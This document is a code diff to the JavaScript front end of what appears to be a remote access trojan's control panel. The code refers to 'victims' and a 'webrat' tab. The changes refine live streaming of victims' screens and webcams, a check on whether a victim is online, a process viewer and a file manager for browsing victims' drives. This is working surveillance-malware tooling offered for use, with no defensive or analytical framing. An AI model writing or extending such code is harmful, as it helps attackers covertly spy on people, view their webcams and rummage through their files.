@@ -9,10 +9,12 @@
   let victimsPollTimer = null;
   let ws = null;
   let activeStream = null;
+  let activeStreamId = 0;
   let currentDevices = { monitors: [], cameras: [] };
   let procsTimer = null;
   let frameCount = 0;
   let fpsTimer = null;
+  let clientWatchTimer = null;
 
   function connectWS() {
     const proto = location.protocol === 'https:' ? 'wss://' : 'ws://';
@@ -23,6 +25,8 @@
     ws.onmessage = (ev) => {
       let msg; try { msg = JSON.parse(ev.data); } catch { return; }
       if (msg.type === 'frame') {
+        if (!activeStream) return;
+        if (msg.streamId && msg.streamId !== activeStreamId) return;
         frameCount++;
         if (msg.stream === 'remote') {
           const img = document.getElementById('remoteImg');
@@ -41,6 +45,16 @@
 
   function sendWS(obj) { if (ws && ws.readyState === 1) ws.send(JSON.stringify(obj)); }
 
+  function showToast(text) {
+    const old = document.querySelector('.toast');
+    if (old) old.remove();
+    const t = document.createElement('div');
+    t.className = 'toast';
+    t.textContent = text;
+    document.body.appendChild(t);
+    setTimeout(() => t.remove(), 3000);
+  }
+
   function startFpsCounter() {
     frameCount = 0;
     if (fpsTimer) clearInterval(fpsTimer);
@@ -52,6 +66,8 @@
   }
   function stopFpsCounter() {
     if (fpsTimer) { clearInterval(fpsTimer); fpsTimer = null; }
+    const el = document.getElementById('fpsLabel');
+    if (el) el.textContent = '0 fps';
   }
 
   document.querySelectorAll('#menuMain .lefe-item-wrapper, .bottom-account-wrapper').forEach(item => {
@@ -75,14 +91,26 @@
     el.classList.add('active');
   }
 
+  function stopStreamOnServer() {
+    if (currentClientHwid) {
+      activeStreamId++;
+      sendWS({ type: 'command', id: 'stop-' + Date.now(), hwid: currentClientHwid, cmd: 'stream_stop', payload: 'all', streamId: activeStreamId });
+    }
+    activeStream = null;
+    stopFpsCounter();
+    ['remoteImg', 'webcamImg'].forEach(id => {
+      const img = document.getElementById(id);
+      if (img) { img.src = ''; img.style.display = 'none'; }
+    });
+  }
+
   function switchTab(tab) {
     currentTab = tab; currentClientHwid = null;
     stopVictimsPoll();
+    if (clientWatchTimer) { clearInterval(clientWatchTimer); clientWatchTimer = null; }
     if (procsTimer) { clearInterval(procsTimer); procsTimer = null; }
-    stopFpsCounter();
+    stopStreamOnServer();
     sendWS({ type: 'unwatch' });
-    if (currentClientHwid) sendWS({ type: 'command', id: 'stop-' + Date.now(), hwid: currentClientHwid, cmd: 'stream_stop', payload: 'all' });
-    activeStream = null;
     if (tab === 'webrat') renderWebRatPage();
     else if (tab === 'userlist') { renderUserList(); startVictimsPoll(); }
     else renderPlaceholder(tab);
@@ -153,15 +181,26 @@
       if (c && c.devices) currentDevices = c.devices;
     } catch {}
     container.innerHTML = `<div class="page-placeholder"><h1>${hwid}</h1><div class="desc">Select an action</div></div>`;
+
+    if (clientWatchTimer) clearInterval(clientWatchTimer);
+    clientWatchTimer = setInterval(async () => {
+      try {
+        const r = await fetch('/api/victims'); const list = await r.json();
+        const c = list.find(x => x.hwid === hwid);
+        if (!c || c.status !== 'online') {
+          clearInterval(clientWatchTimer); clientWatchTimer = null;
+          showToast('Client disconnected');
+          backToMain();
+        }
+      } catch {}
+    }, 2000);
   }
 
   function backToMain() {
-    if (currentClientHwid) {
-      sendWS({ type: 'command', id: 'stop-' + Date.now(), hwid: currentClientHwid, cmd: 'stream_stop', payload: 'all' });
-    }
+    if (clientWatchTimer) { clearInterval(clientWatchTimer); clientWatchTimer = null; }
+    stopStreamOnServer();
     sendWS({ type: 'unwatch' });
-    currentClientHwid = null; activeStream = null;
-    stopFpsCounter();
+    currentClientHwid = null;
     if (procsTimer) { clearInterval(procsTimer); procsTimer = null; }
     menuClient.style.display = 'none'; menuMain.style.display = 'flex';
     menuMain.style.flexDirection = 'column'; menuMain.style.gap = '2px';
@@ -170,11 +209,7 @@
 
   function renderClientSection(action) {
     if (procsTimer) { clearInterval(procsTimer); procsTimer = null; }
-    activeStream = null;
-    stopFpsCounter();
-    if (currentClientHwid) {
-      sendWS({ type: 'command', id: 'stop-' + Date.now(), hwid: currentClientHwid, cmd: 'stream_stop', payload: 'all' });
-    }
+    stopStreamOnServer();
 
     if (action === 'remote') {
       const monitors = currentDevices.monitors || [];
@@ -204,17 +239,14 @@
         const empty = document.getElementById('remoteEmpty');
         if (toggle.checked) {
           activeStream = 'remote';
+          activeStreamId++;
           empty.style.display = 'none'; img.style.display = 'block';
           img.src = '';
-          sendWS({ type: 'command', id: 'start-' + Date.now(), hwid: currentClientHwid, cmd: 'stream_start', payload: JSON.stringify({ stream: 'remote', device: select.value }) });
+          sendWS({ type: 'command', id: 'start-' + Date.now(), hwid: currentClientHwid, cmd: 'stream_start', payload: JSON.stringify({ stream: 'remote', device: select.value }), streamId: activeStreamId });
           startFpsCounter();
         } else {
-          activeStream = null;
-          empty.style.display = 'block'; img.style.display = 'none';
-          img.src = '';
-          sendWS({ type: 'command', id: 'stop-' + Date.now(), hwid: currentClientHwid, cmd: 'stream_stop', payload: 'remote' });
-          stopFpsCounter();
-          const el = document.getElementById('fpsLabel'); if (el) el.textContent = '0 fps';
+          stopStreamOnServer();
+          empty.style.display = 'block';
         }
       });
       img.addEventListener('click', (e) => {
@@ -275,22 +307,19 @@
         const empty = document.getElementById('webcamEmpty');
         if (toggle.checked) {
           activeStream = 'webcam';
+          activeStreamId++;
           empty.style.display = 'none'; img.style.display = 'block';
           img.src = '';
-          sendWS({ type: 'command', id: 'start-' + Date.now(), hwid: currentClientHwid, cmd: 'stream_start', payload: JSON.stringify({ stream: 'webcam', device: select.value }) });
+          sendWS({ type: 'command', id: 'start-' + Date.now(), hwid: currentClientHwid, cmd: 'stream_start', payload: JSON.stringify({ stream: 'webcam', device: select.value }), streamId: activeStreamId });
           startFpsCounter();
         } else {
-          activeStream = null;
-          empty.style.display = 'block'; img.style.display = 'none';
-          img.src = '';
-          sendWS({ type: 'command', id: 'stop-' + Date.now(), hwid: currentClientHwid, cmd: 'stream_stop', payload: 'webcam' });
-          stopFpsCounter();
-          const el = document.getElementById('fpsLabel'); if (el) el.textContent = '0 fps';
+          stopStreamOnServer();
+          empty.style.display = 'block';
         }
       });
     } else if (action === 'processes') {
       container.innerHTML = `
-        <div class="command-panel">
+        <div class="command-panel" style="height:100%;">
           <h2>Processes</h2>
           <div class="subtitle">Client: ${currentClientHwid} — auto refresh</div>
           <div class="result-box" id="procResult">Loading…</div>
@@ -300,7 +329,7 @@
       procsTimer = setInterval(refresh, 2000);
     } else if (action === 'files') {
       container.innerHTML = `
-        <div class="command-panel">
+        <div class="command-panel" style="height:100%;">
           <h2>File manager</h2>
           <div class="subtitle">Client: ${currentClientHwid}</div>
           <div class="fm-drives" id="fmDrives"></div>
@@ -318,6 +347,8 @@
   }
 
   function listDir(path) {
+    const box = document.getElementById('fmList');
+    if (box) box.innerHTML = `<div class="fm-item"><span class="name" style="color:#666;">Loading…</span></div>`;
     sendWS({ type: 'command', id: 'fm-' + Date.now(), hwid: currentClientHwid, cmd: 'files_list', payload: path });
   }
 
@@ -331,7 +362,8 @@
       const box = document.getElementById('fmDrives'); if (!box) return;
       let drives = []; try { drives = JSON.parse(msg.data); } catch {}
       if (!Array.isArray(drives)) return;
-      box.innerHTML = drives.map(d => `<div class="fm-drive" data-path="${d}">${d}</div>`).join('');
+      const existing = drives.filter(d => /^[A-Z]:\\$/.test(d));
+      box.innerHTML = existing.map(d => `<div class="fm-drive" data-path="${d}">${d}</div>`).join('');
       box.querySelectorAll('.fm-drive').forEach(el => el.addEventListener('click', () => {
         box.querySelectorAll('.fm-drive').forEach(x => x.classList.remove('active'));
         el.classList.add('active');
@@ -342,9 +374,13 @@
       const box = document.getElementById('fmList'); if (!box) return;
       let items = []; try { items = JSON.parse(msg.data); } catch {}
       if (!Array.isArray(items)) { box.innerHTML = `<div class="fm-item"><span class="name" style="color:#f55;">Error reading folder</span></div>`; return; }
+      items.sort((a, b) => {
+        if (a.isDir !== b.isDir) return a.isDir ? -1 : 1;
+        return a.name.localeCompare(b.name);
+      });
       if (items.length === 0) { box.innerHTML = `<div class="fm-item"><span class="name" style="color:#666;">Empty folder</span></div>`; return; }
       box.innerHTML = items.map(it => `
-        <div class="fm-item" data-name="${it.name}" data-dir="${it.isDir ? '1' : '0'}">
+        <div class="fm-item ${it.isDir ? 'sort-dir' : ''}" data-name="${it.name}" data-dir="${it.isDir ? '1' : '0'}">
           <span class="icon">${it.isDir ? '📁' : '📄'}</span>
           <span class="name">${it.name}</span>
           <span class="size">${it.isDir ? '' : formatSize(it.size)}</span>
